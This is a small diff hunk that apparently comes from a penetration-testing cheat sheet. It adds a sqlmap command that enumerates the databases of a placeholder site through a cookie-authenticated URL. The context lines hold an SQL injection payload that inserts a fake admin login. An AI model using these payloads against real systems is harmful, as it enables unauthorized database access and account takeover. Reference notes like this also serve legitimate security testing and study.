@@ -1351,4 +1351,8 @@ Metasploit:
 
 `aaa';insert into login values ('fakeAdmin','123456'); --`
 
+**SQLMAP**
+
+`sqlmap -u "http://vulnwebsite/sectionA.php?id=1" --cookie="[cookie]" --dbs` (Extracts databases)
+
 
